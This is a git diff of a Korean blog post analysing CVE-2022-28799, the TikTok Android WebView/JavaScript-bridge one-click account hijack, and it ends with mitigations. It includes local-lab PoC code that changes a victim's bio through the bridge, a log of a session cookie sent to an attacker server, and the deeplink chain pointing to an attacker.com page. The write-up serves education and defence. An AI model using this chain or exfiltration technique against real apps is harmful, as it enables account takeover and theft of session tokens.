@@ -2,7 +2,7 @@
 date = '2026-03-02T20:34:39+09:00'
 draft = false
 title = '[Review] TikTok 1-click account hijacking 분석 (CVE-2022-28799)'
-summary = "Microsoft 보안 연구팀에서 공개한 TikTok 1-click 계정 탈취 취약점 리포트 분석"
+summary = "링크를 누르기만 해도 틱톡 프로필이 바뀌는 과정을 따라가며, 브라우저에서는 막히는 요청이 앱의 WebView에서는 통하는 이유를 분석"
 toc = true
 tags = ["TikTok", "WebView", "Deeplink", "JavaScript Bridge", "Authentication"]
 url = '/review/review-tiktok-1-click-account-hijacking-분석-cve-2022-28799/'
@@ -12,178 +12,309 @@ url = '/review/review-tiktok-1-click-account-hijacking-분석-cve-2022-28799/'
 
 ## 들어가며
 
-글로벌 숏폼 모바일 비디오 플랫폼인 TikTok은 구글 플레이스토어 기준 동아시아용 앱과 글로벌 앱을 합쳐 총 15억 건 이상의 다운로드를 기록하고 있다.
+모르는 링크는 함부로 누르지 말라는 말은 누구나 한 번쯤 들어 봤을 것이다.  
+그런데 비밀번호를 입력하거나 파일을 내려받지 않고, 링크를 누르기만 해도 정말 문제가 생길까? 생긴다면 왜일까?
 
-이처럼 전 세계인이 일상적으로 사용하는 앱이지만 단 한 번의 링크 클릭만으로 사용자의 인지 없이 계정이 완전히 탈취되는 취약점([CVE-2022-28799](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/))이 마이크로소프트 보안 연구팀에 의해 발견되었다.
+2022년 Microsoft가 공개한 틱톡 안드로이드 앱의 취약점 CVE-2022-28799에서는 피해자가 링크를 누르기만 해도 프로필의 소개 글이 다음과 같이 바뀐다.
 
-이 취약점이 성공적으로 트리거되면 공격자는 피해자의 계정을 장악하여 다른 사용자에게 메시지를 전송하고, 피해자의 명의로 임의의 비디오를 업로드할 수 있게 된다.
+![소개 글이 !! SECURITY BREACH !!!로 바뀐 틱톡 프로필 화면](images/profile-bio.png)
 
-이번 글에서는 안드로이드 앱 내부의 검증 로직 우회와 웹 인터페이스의 취약점이 어떻게 연쇄적으로 결합되어 하나의 거대한 익스플로잇 체인을 형성하는지 구체적인 파이프라인을 분석한다.
+*그림 1. PoC 링크를 누른 뒤 바뀐 프로필. 출처: [Microsoft](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/)*
 
-본격적인 PoC 분석에 앞서, 익스플로잇 과정을 충분히 이해할 수 있도록 공격의 발판이 된 안드로이드 프레임워크의 핵심 기술들을 먼저 짚고 넘어간다.
+> “링크를 누르기만 했는데, 어떻게 내 프로필까지 바뀔 수 있었을까?”
+
+나는 웹 취약점이나 단순한 API 취약점과 달리 모바일 앱 환경에서만 가능한 취약점이 궁금했고, 이번에는 [Microsoft의 분석](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/)을 따라 이 사례를 분석해 보기로 했다.
 
 ---
 
-## 취약점 분석을 위한 사전 개념
+## 브라우저에서 링크를 누르면
 
-이 공격은 앱의 Deeplink 처리 과정에서 시작되어, 최종적으로 WebView의 권한이 탈취되며 완성된다.  
-공격의 페이로드를 이해하기 위해 다음 두 가지 개념을 명확히 이해해야 한다.
+먼저 앱이 아닌 브라우저에서 링크를 누른 경우를 확인해 보자.  
+로그인할 수 있는 서비스와 공격자의 서버를 로컬에 하나씩 띄우고, 서비스에 로그인된 Chromium으로 공격자의 페이지를 연다. 이 페이지는 열리자마자 피해자의 프로필을 읽고 소개 글을 바꾸려고 한다.
 
-### WebView와 JavaScript Interface
+```js
+// http://attacker.localhost:7002/poc
+const profile = "http://service.localhost:7001/profile";
 
-안드로이드의 WebView 컴포넌트는 앱 내부에서 자체적으로 웹 페이지를 띄워주는 역할을 한다.  
-이때 개발자는 `addJavascriptInterface` API를 사용하여 앱(Java)과 웹(JavaScript) 사이의 Bridge를 생성할 수 있다.  
-즉, 로드된 웹 페이지의 JavaScript 코드가 앱 내부에 구현된 특정 Java 클래스의 메서드를 직접 호출할 수 있게 되는 것이다.
+// 프로필 읽기
+await fetch(profile, { credentials: "include" });
 
-예를 들어, 웹 페이지 내에서 `injectObject.foo()` 라는 자바스크립트 코드를 실행하면, 앱 내부에 구현된 `foo()` Java 메서드가 동작하게 된다.  
-안드로이드 API level 18부터는 보안을 위해 [`@JavascriptInterface`](https://developer.android.com/reference/android/webkit/JavascriptInterface) 어노테이션이 명시된 메서드만 호출할 수 있도록 제한하고 있다.  
-하지만 이 기능은 양날의 검이다.  
-만약 공격자가 Webview에 신뢰할 수 없는 임의의 웹 콘텐츠를 로드할 수 있게 된다면, JavaScript Interface Injection을 통해 앱의 권한으로 다양한 내부 기능을 마음대로 실행할 수 있게 되며, 이는 데이터 유출이나 임의 코드 실행 등의 치명적인 결과로 이어진다.
-
-### Deeplink와 Internal Scheme
-
-[Deep Link](https://developer.android.com/training/app-links/create-deeplinks?hl=ko)는 특정 Scheme와 호스트로 구성되어, 사용자를 모바일 앱 내의 특정 Activity로 직접 이동시키는 특수한 하이퍼링크다.  
-외부에서 딥링크를 호출하기 위해서는 앱의 안드로이드 Manifest에 [Intent Filter](https://developer.android.com/guide/components/intents-filters?hl=ko)가 명시되어 있어야 한다.
-
-Intent Filter 사용 예시 코드는 다음과 같다.
-
-```xml
-<activity
-    android:name="com.example.android.GizmosActivity"
-    android:label="@string/title_gizmos" >
-    <intent-filter android:label="@string/filter_view_http_gizmos">
-        <action android:name="android.intent.action.VIEW" />
-        <category android:name="android.intent.category.DEFAULT" />
-        <category android:name="android.intent.category.BROWSABLE" />
-        <!-- Accepts URIs that begin with "http://www.example.com/gizmos” -->
-        <data android:scheme="http"
-              android:host="www.example.com"
-              android:pathPrefix="/gizmos" />
-        <!-- note that the leading "/" is required for pathPrefix-->
-    </intent-filter>
-    <intent-filter android:label="@string/filter_view_example_gizmos">
-        <action android:name="android.intent.action.VIEW" />
-        <category android:name="android.intent.category.DEFAULT" />
-        <category android:name="android.intent.category.BROWSABLE" />
-        <!-- Accepts URIs that begin with "example://gizmos” -->
-        <data android:scheme="example"
-              android:host="gizmos" />
-    </intent-filter>
-</activity>
+// 소개 글 바꾸기
+await fetch(profile, {
+  method: "POST",
+  credentials: "include",
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({ bio: "!! SECURITY BREACH !!" }),
+});
 ```
 
-특히 틱톡 앱은 사용자의 편의성을 위해 [`autoVerify`](https://developer.android.com/training/app-links/verify-applinks?hl=ko) 속성을 이용한 안드로이드 앱 링크 기능을 사용한다. 
-이 속성이 적용된 `m.tiktok.com` 과 같은 도메인 링크를 클릭하면, 사용자는 어떤 앱으로 열지 묻는 알림을 거치지 않고 즉시 틱톡 앱이 실행되며 해당 컴포넌트로 라우팅된다.
+페이지의 콘솔과 서비스가 받은 요청은 다음과 같았다.
 
-하지만 모든 딥링크가 외부에 노출된 것은 아니다.  
-앱 내부의 컴포넌트끼리 데이터를 교환하기 위해 사용하는 Internal Deeplink도 존재한다.  
-외부 브라우저 등에서 이러한 Internal Deeplink를 직접 호출하려고 시도하면, 안드로이드 시스템은 적절한 핸들러를 찾지 못해 "unable to resolve Intent" 에러를 반환하며 접근을 차단한다.
+```text
+[페이지] GET  → TypeError: Failed to fetch
+[페이지] POST → TypeError: Failed to fetch
 
----
+[서비스] GET /profile (쿠키 있음)
+[서비스] OPTIONS /profile (쿠키 없음)
+[서비스] 소개 글: 안녕하세요
+```
 
-## PoC.1 Entry Point 노출 및 Deeplink 검증 우회
+두 요청 모두 실패했고 소개 글도 바뀌지 않았다.  
+GET 요청은 로그인 쿠키와 함께 서비스에 도착했지만, 브라우저가 그 응답을 공격자의 페이지에 넘겨주지 않았다.  
+본문이 JSON인 POST 요청은 전송되지도 않았다. 브라우저가 이 요청을 보내도 되는지 서비스에 `OPTIONS`로 먼저 물었고, 서비스가 허락하지 않았기 때문이다.
 
-앞서 살펴본 배경지식들이 실제 틱톡 서비스에서 어떻게 취약점으로 발현되었는지, 첫 번째 공격 파이프라인을 단계별로 분석해 본다.  
-이 단계의 핵심 목표는 외부에서 접근할 수 없는 틱톡 앱 내부의 웹뷰를 강제로 실행시키고, 도메인 필터링 로직을 우회하여 공격자의 악성 서버를 띄우는 것이다.
+(로그인 쿠키에는 `SameSite=None`을 지정해 두었다. 지정하지 않으면 Chromium에서는 GET 요청에도 쿠키가 실리지 않는다.)
 
-### Exported Deeplink를 통한 내부 Scheme 트리거
-
-틱톡 안드로이드 앱은 수많은 딥링크 스킴을 사용하며, 이 중 일부는 Manifest에 노출되어 있고 일부는 내부 컴포넌트 간 통신에만 사용된다. 
-공격의 첫 Entry Point가 된 곳은 Manifest를 통해 Exported되어 있던 `https://m.tiktok[.]com/redirect` 딥링크이다.  
-이 딥링크는 특정 클래스에 의해 처리되며, 쿼리 파라미터를 통해 앱 내의 다양한 컴포넌트로 URI를 리다이렉트하는 역할을 수행한다.
-
-공격자는 바로 이 기능을 악용했다.  
-외부에서 직접 호출할 경우 안드로이드 시스템에 의해 차단되는 Internal Scheme을 `redirect` 딥링크의 파라미터로 전달한 것이다.  
-그 결과, 공격자는 외부에 노출되지 않은 내부 액티비티(예: `CrossPlatformActivity`)를 외부망에서 강제로 호출하여 앱의 공격 표면을 크게 넓힐 수 있었다.  
-공격자가 구성한 페이로드의 형태는 내부 스킴인 `[redacted-internal-scheme]://webview?url=`을 트리거하여 웹뷰를 실행하는 구조를 가진다.
-
-### 서버 파라미터 조작 및 필터 우회
-
-내부 웹뷰를 강제로 띄우는 데는 성공했지만, 공격자의 악성 사이트를 무조건 로드할 수 있는 것은 아니었다.  
-틱톡 앱은 `webview?url=` 파라미터를 통해 전달된 URL이 신뢰할 수 있는 호스트인지 확인하기 위해 자체적인 필터링을 수행하고 있었다.  
-예를 들어, `https://www.tiktok[.]com`과 같은 정상 도메인은 렌더링되지만, `https://www.example[.]com`과 같은 신뢰할 수 없는 도메인을 삽입하면 필터에 의해 로드가 거부된다.
-
-분석 결과, 이 필터링 판단은 클라이언트 단이 아닌 특정 HTTP GET 요청에 대한 서버 측의 응답을 기반으로 이루어지고 있었다.  
-하지만 공격자는 정적 분석을 통해 딥링크에 두 개의 특정 파라미터를 추가로 덧붙임으로써 이 서버 사이드 검증 로직을 우회할 수 있음을 발견해 낸다.
-
-이러한 필터 우회의 결과로 틱톡 앱의 `CrossPlatformActivity`에 부착된 Webview는 공격자의 웹사이트를 성공적으로 로드하게 된다.
-
-### JavaScript Bridge 장악
-
-가장 치명적인 문제는 이 Webview의 권한이었다. 앞서 사전 개념에서 언급한 `addJavascriptInterface` 기능이 이 웹뷰에서 과도하게 허용되어 있었다.
-
-필터링 우회를 통해 로드된 공격자의 웹사이트는 틱톡 앱이 생성한 JavaScript Bridge 인스턴스에 완전히 접근할 수 있는 권한을 얻게 된다.  
-이는 곧 공격자의 웹사이트 내에 심어진 자바스크립트 코드가 틱톡 앱의 내부 패키지(`[redacted].bridge.*`)에 구현된 70개 이상의 Java 메서드들을 마음대로 호출할 수 있는 상태가 되었음을 의미한다.
+이처럼 서비스가 허락하지 않은 다른 출처의 페이지가 응답을 읽지 못하게 막는 브라우저의 규칙을 [동일 출처 정책(Same-Origin Policy)](https://developer.mozilla.org/ko/docs/Web/Security/Defenses/Same-origin_policy)이라고 한다.  
+즉, 브라우저에서는 링크를 눌러 공격자의 페이지가 열리더라도, 그 페이지가 로그인된 내 프로필을 마음대로 읽거나 바꿀 수 없다.  
+(물론 가짜 로그인 페이지에 비밀번호를 입력하거나, 서비스에 CSRF 같은 취약점이 있다면 브라우저에서도 피해가 생길 수 있다.)
 
 ---
 
-## PoC.2 Account takeover
+## 앱 안의 WebView에서 열어 보면
 
-앞선 취약점들을 통해 공격자는 틱톡 앱 내부 웹뷰의 권한을 획득하는 데 성공했다.  
-이제 공격자의 목표는 획득한 JavaScript Bridge 제어권을 활용해 피해자의 세션 권한으로 API를 호출하고, 계정을 탈취하는 것이다.
+그렇다면 이번 사례는 어떻게 이 차단을 우회했을까?
 
-### Exposed Functionality 접근
+가장 먼저 떠오르는 차이는 페이지가 브라우저가 아닌 앱 안에서 열렸다는 점이다. 안드로이드 앱은 웹페이지를 띄울 때 WebView를 사용한다.  
+하지만 WebView 하나로 된 작은 안드로이드 앱을 만들어 같은 페이지를 열어 보면, 두 요청 모두 똑같이 실패하고 소개 글도 `안녕하세요` 그대로 남는다. WebView도 Chromium으로 만들어져 있어 같은 정책을 따르기 때문이다.
 
-틱톡 안드로이드 앱의 Webview에 로드된 공격자의 웹페이지는 이제 `[redacted].bridge.*` 패키지 하위에 구현된 70개 이상의 Java 메서드에 접근할 수 있게 되었다.  
-이 메서드들 중에는 사용자의 프라이빗 비디오나 프로필 설정과 같은 민감한 데이터를 조회하고 수정할 수 있는 기능이 포함되어 있었다.
+즉, 앱 안에서 열렸다는 것만으로는 이 차단을 우회할 수 없다. 틱톡의 WebView에는 브라우저에 없는 기능이 하나 더 있었다.
 
-가장 치명적인 점은 이 메서드들을 통해 매개변수로 전달된 임의의 URL로 인증된 HTTP 요청을 수행할 수 있다는 것이었다.  
-메서드는 JSON 문자열 형태의 파라미터를 받아 POST 요청의 Body를 구성하고, HTTP 헤더를 포함한 결과를 자바스크립트 콜백으로 반환하는 구조를 띄고 있었다.  
-즉, 인증된 요청을 수행할 수 있는 메서드 중 단 하나만 통제하더라도 공격자는 틱톡 사용자의 계정을 탈취할 수 있는 상태가 된 것이다.
+### JavaScript Bridge
 
-### 토큰 탈취 및 프로필 변조
+앱 안에서 열린 이벤트 페이지의 버튼을 누르면 앱의 촬영 화면이나 친구 목록이 열리는 경우가 있다.  
+웹페이지에는 앱의 화면을 여는 기능이 없으므로, 이런 버튼이 동작하려면 앱이 자신의 기능을 페이지에서 부를 수 있게 열어 주어야 한다. 안드로이드에서는 [`addJavascriptInterface()`](https://developer.android.com/reference/android/webkit/WebView#addJavascriptInterface(java.lang.Object,%20java.lang.String))로 자바 객체를 WebView에 넣어 주며, 이렇게 만든 통로를 JavaScript Bridge라고 부른다.
 
-이제 공격자는 발견한 취약점들을 엮어 완성된 악성 링크를 피해자에게 전송한다.  
-피해자가 이 링크를 클릭했을 때 발생하는 익스플로잇 체인 흐름은 다음과 같다.
+다음은 틱톡이 페이지에 열어 준 메서드이다. 이름은 원문에서 가린 것이다.
 
-먼저 피해자가 링크를 클릭하면 틱톡 앱의 딥링크 필터링 우회 취약점이 트리거되며, 앱 내부의 웹뷰가 공격자의 서버인 `https://www.attacker[.]com/poc`를 로드한다.
+```java
+@JavascriptInterface
+public void [redacted](String arg1) {
+    super.[redacted](arg1);
+}
+```
 
-이후 공격자의 서버는 JavaScript Bridge에 접근할 수 있는 악성 자바스크립트 코드가 담긴 HTML을 반환한다.  
-이 스크립트는 앱 내부의 Java 메서드를 호출하여 비디오 업로드 인증 토큰을 요청하고, 브라우저의 내장 객체인 `XMLHttpRequest`를 통해 획득한 토큰과 요청 헤더를 공격자의 서버로 빼돌린다.
+Android 4.2(API 17) 이상을 대상으로 만든 앱에서는 [`@JavascriptInterface`](https://developer.android.com/reference/android/webkit/JavascriptInterface)가 붙은 메서드만 페이지에서 부를 수 있다. 페이지에서 위 메서드를 부르는 코드는 다음과 같다.
 
-![image.png](images/image.png)|![image.png](images/image1.png)
----|---|
+```js
+window.[redacted].[redacted](JSON.stringify({
+  "func": "foo",
+  "params": {"arg1": "arg1 assigned value", "arg2": "arg2 assigned value"}
+}));
+```
 
-마지막으로 공격자의 스크립트는 피해자의 프로필 소개 글을 변경하는 API를 호출하여, 그 내용을 `"!! SECURITY BREACH !!"`로 변조한다.
+`func`에 이름을 적으면 앱이 그 이름의 메서드를 찾아 `params`를 넣고 실행한다. 즉, 페이지에 열어 준 메서드는 하나지만 이를 통해 앱 안의 다른 메서드까지 부를 수 있다.  
+원문에서는 이 통로로 부를 수 있는 메서드를 70개 넘게 찾았고, 그중에는 페이지가 넘긴 URL로 로그인된 HTTP 요청을 보내고 응답을 헤더까지 돌려주는 메서드도 있었다.
 
-![image.png](images/image2.png)
----|
+방금 만든 앱에도 이 메서드처럼 페이지가 넘긴 URL로 로그인 쿠키를 붙여 요청을 보내는 브리지를 넣었다. 조금 전에 막힌 요청을 `fetch` 대신 이 브리지에 맡기면 다음과 같이 된다.
 
-피해자는 단순히 링크를 클릭했을 뿐이지만, 백그라운드에서는 위와 같은 과정이 처리되며 계정 권한이 공격자에게 넘어가게 된다.
+```js
+bridge.call(JSON.stringify({
+  func: "request",
+  params: { url: profile, body: { bio: "!! SECURITY BREACH !!" } },
+}));
+```
+
+```text
+[페이지] 브리지 → {"bio":"!! SECURITY BREACH !!", ...}
+
+[서비스] POST /profile (쿠키 있음)
+[서비스] 소개 글: !! SECURITY BREACH !!
+```
+
+이번에는 소개 글이 바뀌었고, `fetch`로는 읽을 수 없던 응답까지 돌아왔다.
+
+---
+
+## `Origin`이 없는 요청
+
+브리지로 보낸 요청은 왜 차단되지 않았을까?  
+서비스에 도착한 두 요청의 헤더를 비교하면 차이가 보인다.
+
+```text
+fetch
+  Origin: http://attacker.localhost:7002
+  User-Agent: Mozilla/5.0 (Linux; ...
+
+브리지
+  Origin: (없음)
+  User-Agent: Dalvik/2.1.0 (Linux; ...
+```
+
+브리지로 보낸 요청에는 어느 출처의 페이지가 보냈는지 나타내는 `Origin`이 없다. `User-Agent`의 Dalvik은 안드로이드에서 자바 코드를 실행하던 환경의 이름으로, 앱이 자바 코드로 보낸 요청에 지금도 붙는다.  
+즉, 페이지가 브리지를 부르면 앱의 자바 코드가 요청을 대신 보낸다. 동일 출처 정책은 페이지가 보내는 요청에 적용되는 규칙이므로 앱이 직접 보내는 요청은 차단되지 않고, 서비스도 이를 로그인된 앱의 정상적인 요청과 구분하기 어렵다.
+
+![브라우저에서는 페이지의 fetch 요청에 대한 응답이 출처 확인에서 막히고, 앱에서는 브리지를 거쳐 앱의 자바 코드가 요청을 보낸 뒤 응답을 페이지에 돌려주는 비교](images/who-sends.svg)
+
+*그림 2. 공격자의 페이지가 요청을 보냈을 때 지나는 길.*
+
+그렇다면 앱이 브리지를 부른 페이지를 확인해서, 틱톡의 페이지일 때만 요청을 보내면 되지 않을까?
+
+안드로이드의 [`addJavascriptInterface()` 문서](https://developer.android.com/reference/android/webkit/WebView#addJavascriptInterface(java.lang.Object,%20java.lang.String))를 보면 이 방식으로는 확인할 수 없다. 이렇게 넣은 객체는 WebView에 열린 페이지는 물론 그 안의 iframe까지 모든 프레임에 들어가고, 앱 쪽에서는 어느 출처의 프레임이 불렀는지 알 방법이 없다고 적혀 있다.  
+따라서 이 WebView에서 열리기만 하면 공격자의 페이지도 틱톡의 페이지와 똑같이 브리지를 부를 수 있었다.
+
+원문의 PoC 페이지는 이 브리지로 영상을 올릴 때 쓰는 토큰을 요청하고, 돌아온 응답을 `XMLHttpRequest`로 공격자의 서버에 보낸다. 그림 1의 소개 글을 바꾼 것도 이 페이지이다.
+
+![video_token_v5 안에 access_key_id와 session_token 등이 들어 있는 응답](images/upload-token.png)
+
+*그림 3. 공격자의 서버가 받은 응답의 일부. 출처: [Microsoft](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/)*
+
+[카카오톡의 사례](/review/review-kakaotalk-1-click-account-hijacking-%EB%B6%84%EC%84%9D-cve-2023-51219/)에서는 WebView가 어디로 이동하든 토큰을 함께 보냈기 때문에, 공격자의 서버로 이동시키는 것만으로 토큰을 얻을 수 있었다.  
+틱톡에서는 페이지가 열리는 것만으로 토큰이 넘어오지는 않지만, 앱이 요청을 보낼 주소를 페이지에서 정할 수 있었다. 원문은 이 주소에 공격자의 서버를 적으면 사용자의 쿠키와 요청 헤더를 그대로 기록할 수 있다고 설명한다. 실험용 앱에서도 `url`만 공격자의 서버로 바꾸자 로그인 쿠키가 그쪽에 도착했다.
+
+```text
+[공격자] GET /collect
+  Cookie: session=victim-session
+```
+
+이제 공격자의 페이지를 이 WebView에서 열기만 하면 된다. 그렇다면 링크만으로 이 WebView에서 공격자의 주소를 열 수 있을까?
+
+---
+
+## 앱 밖에서는 열리지 않는 딥링크
+
+틱톡에서 이 WebView를 여는 딥링크는 다음과 같은 모양이다.
+
+```text
+[redacted-internal-scheme]://webview?url=<열 주소>
+```
+
+카카오톡의 딥링크는 도메인이 `buy.kakao.com`으로 정해져 있었는데, 여기서는 주소 전체를 `url`로 받는다. 이대로라면 공격자의 주소를 적어 보내면 끝날 것 같다.
+
+하지만 이 스킴은 앱 안에서만 사용할 수 있다. 실험용 앱에도 밖에 공개하지 않은 `internal://` 스킴을 두고 앱 밖에서 부르면 다음과 같이 실패한다.
+
+```text
+$ adb shell am start \
+    -a android.intent.action.VIEW \
+    -d 'internal://webview?url=...'
+
+Error: Activity not started,
+unable to resolve Intent { ... }
+```
+
+링크를 누르면 안드로이드는 설치된 앱들이 매니페스트에 선언해 둔 딥링크 중에서 그 링크를 열 수 있는 앱을 찾는다. 선언하지 않은 스킴은 찾을 수 없으므로, 피해자가 이런 링크를 눌러도 틱톡은 열리지 않는다.
+
+그렇다면 앱 밖에서도 열리는 딥링크를 거쳐 갈 수는 없을까?  
+원문이 틱톡 앱에서 찾은 딥링크 목록에는 다음 주소가 있었다.
+
+```text
+https://m.tiktok.com/redirect
+```
+
+`redirect`라는 이름처럼, 쿼리 파라미터로 받은 URI를 앱의 다른 화면으로 넘겨주는 딥링크이다. 그 파라미터에 내부 스킴을 적으면 어떻게 될까?  
+실험용 앱에도 같은 역할을 하는 `/redirect`를 공개해 두고, 방금 실패한 딥링크를 파라미터로 넣으면 결과는 다음과 같다.
+
+```text
+$ adb shell am start \
+    -a android.intent.action.VIEW \
+    -d 'https://m.service.example/redirect?target=internal%3A%2F%2Fwebview%3Furl%3D...'
+
+redirect → internal://webview?url=...
+WebView  → http://attacker.localhost:7002/poc
+```
+
+이번에는 WebView까지 열린다.  
+내부 딥링크를 앱 밖에서 직접 부르면 막히지만, `/redirect`를 거치면 앱이 스스로 내부 딥링크를 여는 것이 되어 막히지 않는다. 원문에서도 같은 방법으로 틱톡의 공개되지 않은 화면을 열 수 있었다.
+
+게다가 `m.tiktok.com`은 도메인과 앱의 관계까지 확인된 [앱 링크(App Links)](https://developer.android.com/training/app-links?hl=ko)여서, 링크를 누르면 어떤 앱으로 열지 묻지 않고 바로 틱톡이 열린다.  
+사용자가 링크를 누르기 전에 주소를 확인하더라도 실제 틱톡의 도메인이 보이므로, 모르는 링크라고 의심하기 어렵다.
+
+---
+
+## 서버 측 주소 검사는 어떻게 우회되었을까?
+
+이제 `url`에 공격자의 주소를 적으면 될 것 같지만, 틱톡은 페이지를 열기 전에 주소를 한 번 더 검사하고 있었다.  
+`https://www.tiktok.com`을 넣으면 페이지가 열리지만, `https://www.example.com`을 넣으면 다음과 같이 거부된다.
+
+![https://www.example.com은 안전하지 않은 링크일 수 있다는 틱톡 앱의 경고 화면](images/rejected-url.png)
+
+*그림 4. 신뢰하지 않는 주소를 거부한 화면. 출처: [Microsoft](https://www.microsoft.com/en-us/security/blog/2022/08/31/vulnerability-in-tiktok-android-app-could-lead-to-one-click-account-hijacking/)*
+
+원문에 따르면 틱톡은 `/redirect`가 내부 딥링크를 여는 것이 추가적인 우려를 만들지는 않는다고 답했는데, 이 검사가 뒤에 있었기 때문으로 추측된다.
+
+이 검사는 서버에서 이루어진다. 앱이 서버에 HTTP GET 요청을 보내고, 돌아온 응답에 따라 페이지를 열지 말지를 정한다.  
+클라이언트 측 검증은 사용자가 우회할 수 있으므로 서버에서 검증해야 한다는 것은 웹에서도 기본이니, 여기까지만 보면 문제가 없어 보인다.
+
+그런데 이 검사는 딥링크에 파라미터 두 개를 추가하는 것만으로 우회되었다.  
+어떤 파라미터인지는 공개되지 않았지만, 앱의 코드를 정적 분석해서 찾은 것이므로 서버 측 취약점은 아닌 것으로 보인다. 딥링크에 특정 파라미터가 있으면 앱이 서버의 검사를 건너뛰도록 구현되어 있었던 것으로 추측된다.  
+즉, 검사를 서버에서 하더라도 검사할지 말지를 딥링크의 파라미터로 정할 수 있다면, 공격자도 그 파라미터를 추가해 검사를 건너뛸 수 있다.
+
+지금까지의 과정을 이어 보면 피해자가 누른 링크는 다음과 같은 구조가 된다.
+
+```text
+https://m.tiktok.com/redirect?…=
+  → 틱톡 앱이 바로 열린다
+[redacted-internal-scheme]://webview
+  → 내부 WebView를 연다
+?url=https://www.attacker.com/poc
+  → 공격자의 페이지를 띄운다
+&…&…
+  → 주소 검사를 우회한다
+```
+
+카카오톡에서는 공격자의 서버까지 가기 위해 `kakao.com` 안에서 리다이렉트와 XSS를 하나씩 찾아야 했다.  
+틱톡에서는 웹페이지의 취약점을 하나도 쓰지 않고, 링크에 적은 값만으로 브리지가 붙은 WebView에 공격자의 페이지가 열렸다.
 
 ---
 
 ## 대응 방안
 
-지금까지 살펴본 CVE-2022-28799 역시 거창한 제로데이 취약점이 아닌, 딥링크 처리와 웹뷰의 자바스크립트 인터페이스 허용이라는 애플리케이션 개발 단계에서의 설정 및 검증 누락에서 기인했다.  
-틱톡 측은 리포트를 받은 후 즉각적으로 패치를 릴리즈했지만, 하이브리드 앱 환경에서 근본적인 방어를 위해서는 다음과 같은 아키텍처 관점의 보안이 요구된다.
+틱톡은 2022년 2월에 제보를 받고 한 달이 지나기 전에 수정된 버전을 배포했으며, 실제로 악용된 정황은 발견되지 않았다고 한다. [CVE 항목](https://nvd.nist.gov/vuln/detail/CVE-2022-28799)에는 23.7.3 이전 버전이 영향을 받는 것으로 적혀 있다.
 
-### Trusted Domain 화이트리스트 검증
+### 브리지를 부를 수 있는 출처 정하기
 
-웹뷰에 외부 웹 콘텐츠를 로드해야 할 경우, 신뢰할 수 있는 화이트리스트를 엄격하게 적용해야 한다.  
-이때 도메인을 검증하는 과정에서 부분 문자열 비교 방식을 사용해서는 안 되며, 만료된 도메인을 공격자가 탈취하여 악용하지 못하도록 화이트리스트 도메인의 만료일을 주기적으로 추적해야 한다.  
-또한 스테이징 서버나 내부 네트워크 도메인을 승인 목록에 포함할 경우, 공격자의 Spoofing에 의해 웹뷰가 장악될 위험이 있으므로 제외해야 한다.
+`addJavascriptInterface()`로는 누가 불렀는지 알 수 없으니, 브리지를 붙이는 방법부터 바꿀 필요가 있다.  
+안드로이드 문서가 권장하는 [`addWebMessageListener()`](https://developer.android.com/develop/ui/views/layout/webapps/native-api-access-jsbridge?hl=ko)는 브리지를 넣어 줄 출처를 함께 받는다.
 
-### 기본 브라우저 사용 및 JS Interface 최소화
+```java
+WebViewCompat.addWebMessageListener(
+    webView,
+    "bridge",
+    Set.of("http://service.localhost:7001"),
+    listener);
+```
 
-앱의 권한으로 임의의 코드가 실행될 위험을 막기 위해, `addJavascriptInterface`의 사용은 피할 수 없는 경우가 아니라면 최소화해야 한다.  
-만약 앱의 승인된 도메인 목록에 속하지 않는 URL을 열어야 한다면, 앱 내장 웹뷰가 아닌 디바이스의 기본 브라우저를 통해 열도록 처리하여 앱과 웹의 권한을 물리적으로 분리하는 것이 안전하다.
+실험용 앱에서 브리지를 붙이는 방법만 바꾸고, 페이지에서 `typeof bridge`를 출력하면 다음과 같다.
+
+```text
+addJavascriptInterface()
+  서비스의 페이지 → object
+  공격자의 페이지 → object
+
+addWebMessageListener()
+  서비스의 페이지 → object
+  공격자의 페이지 → undefined
+```
+
+허용한 서비스의 페이지에는 브리지가 들어가지만 공격자의 페이지에는 부를 브리지가 없다. 주소 검사가 우회되어 공격자의 페이지가 열리더라도 앱의 기능은 사용할 수 없는 것이다.
+
+### 딥링크로 받은 값 확인하기
+
+`/redirect`는 넘겨줄 수 있는 화면을 정해 두고, 브리지가 붙은 WebView처럼 내부에서만 쓰는 화면은 제외해야 한다.  
+주소를 검사할지 말지도 링크로 받은 값에 따라 달라지지 않아야 한다.
+
+원문은 허용 목록에 없는 주소라면 앱의 WebView 대신 기본 브라우저로 열라고 권고한다. 처음의 실험에서 보았듯이 같은 페이지라도 브라우저에서 열리면 프로필을 읽지도 바꾸지도 못한다.  
+허용 목록과 비교할 때는 문자열의 일부가 아닌 도메인 전체를 비교하고, 만료된 도메인이 목록에 남지 않도록 관리하는 것도 필요하다.
 
 ---
 
 ## 마치며
 
-본 글에서 분석한 취약점은 이전에 포스팅했던 [카카오톡의 사례](/review/review-kakaotalk-1-click-account-hijacking-%EB%B6%84%EC%84%9D-cve-2023-51219/)와 마찬가지로, 안드로이드의 강력한 보안 모델이 적용되어 있더라도 모바일 앱과 웹이 교차하는 지점에서의 사소한 검증 누락이 시스템 붕괴로 이어질 수 있음을 보여준다.
+링크를 누르기만 했는데 프로필까지 바뀔 수 있었던 이유는, 공격자의 페이지가 앱의 기능을 부를 수 있는 WebView에서 열렸기 때문이다.  
+브라우저에서는 동일 출처 정책이 공격자의 페이지가 보낸 요청을 막아 주었다. 반면 틱톡의 WebView에서는 브리지를 통해 앱이 로그인된 요청을 대신 보내 주었고, 어느 출처의 페이지가 불렀는지는 확인하지 않았다.
 
-다행히 이 취약점은 마이크로소프트 보안 연구팀의 책임 있는 공개를 통해 2022년 2월 틱톡에 전달되었고, 한 달도 되지 않아 신속하게 패치되었다.  
-현대의 플랫폼 환경에서는 다양한 기종과 기술이 복잡하게 얽혀 있는 만큼, 보안 업계의 긴밀한 위협 인텔리전스 공유와 범산업적인 협력이 중요하다.  
-이 분석 글이 모바일 딥링크와 웹뷰를 다루는 수많은 개발자와 보안 연구자들에게 직관적인 인사이트를 제공하기를 바란다.
+그 WebView를 여는 데 사용된 것은 `/redirect`에 넣은 내부 딥링크와 검사를 우회하는 파라미터 두 개였다.  
